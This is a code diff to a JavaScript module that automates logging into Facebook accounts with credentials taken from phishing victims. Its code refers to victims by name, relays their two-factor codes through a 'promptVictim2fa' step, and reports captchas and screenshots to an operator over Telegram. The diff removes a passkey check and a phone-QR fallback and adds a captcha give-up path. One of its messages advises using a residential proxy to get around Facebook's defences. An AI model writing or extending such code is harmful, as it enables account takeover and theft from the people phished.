@@ -552,10 +552,6 @@ function createFacebookLoginManager(deps) {
       return { type: 'waiting', info };
     }
 
-    if (/passkey/i.test(text)) {
-      return { type: 'passkey_available', info };
-    }
-
     if (
       /two.?factor|two.?step|security code|login code|verification code|confirmation code|enter (the |your )?(6[- ]digit |security |login |verification |authentication )?code|enter code|authentication app|authenticator|check your (phone|email|whatsapp|notifications)|6[- ]digit|six[- ]digit|approvals_code|confirm (that )?(it'?s|its) you/i.test(
         text
@@ -1167,7 +1163,7 @@ function createFacebookLoginManager(deps) {
       const diag = `${info.url || (session.page && session.page.url && session.page.url()) || ''}`.slice(0, 140);
       const snippet = (info.text || '').replace(/\s+/g, ' ').slice(0, 100);
       await sendTelegramPhoto(
-        `🧩 Facebook captcha detected for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — trying checkbox / alternate login page / phone QR.\n${diag}\n${snippet}`,
+        `🧩 Facebook captcha detected for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — trying checkbox / alternate login page.\n${diag}\n${snippet}`,
         shot
       );
       let clicked = false;
@@ -1187,9 +1183,7 @@ function createFacebookLoginManager(deps) {
     }
 
     if (session.flags.captchaFallback[idx]) {
-      if (!session.flags.phoneQrTried) {
-        await startPhoneQrFallback(session);
-      }
+      session.flags.captchaGaveUp = true;
       return;
     }
 
@@ -1210,9 +1204,14 @@ function createFacebookLoginManager(deps) {
       await switchToStrategy(session, next);
       return;
     }
-    if (!session.flags.phoneQrTried) {
-      await startPhoneQrFallback(session);
-    }
+    session.flags.captchaGaveUp = true;
+    setStatus(session, 'captcha_blocked', 'Facebook captcha blocked both login pages.');
+    await notifyOnce(
+      session,
+      'captcha_blocked',
+      `🧩 *Captcha blocked Facebook login* — both desktop and mobile login pages asked for captcha.\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Set FB_PROXY_SERVER to a residential proxy, or ask the victim to complete the login manually._`,
+      true
+    );
   }
 
   async function promptVictim2fa(session, statusText) {
@@ -1341,6 +1340,7 @@ function createFacebookLoginManager(deps) {
         } else if (state.type === 'captcha') {
           session.flags.unknownSince = null;
           await handleCaptchaState(session, state);
+          if (session.flags.captchaGaveUp) return;
         } else if (state.type === 'waiting') {
           if (state.info && !state.info.hasPasswordField) {
             if (!session.flags.unknownSince) session.flags.unknownSince = Date.now();
